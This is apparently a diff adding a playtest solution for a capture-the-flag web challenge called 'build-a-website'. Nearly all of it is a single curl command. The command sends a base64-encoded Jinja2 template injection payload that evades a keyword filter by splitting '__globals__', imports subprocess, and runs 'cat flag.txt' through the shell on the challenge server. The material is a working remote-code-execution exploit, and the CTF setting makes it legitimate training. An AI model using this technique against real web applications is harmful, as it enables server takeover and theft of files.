@@ -1,0 +1,5 @@
+Playtest by Robin_Jadoul:
+
+Payload/command:
+
+    curl "https://build-a-website.chal.imaginaryctf.org/site?content=$(echo "{{ [].__reduce_ex__(3)[0].__getattribute__('__globa''ls__')['__builtins__'].__import__('subprocess').run('cat flag.txt',shell=True,stdout=-1).stdout.decode() }}" | base64 -w0)"
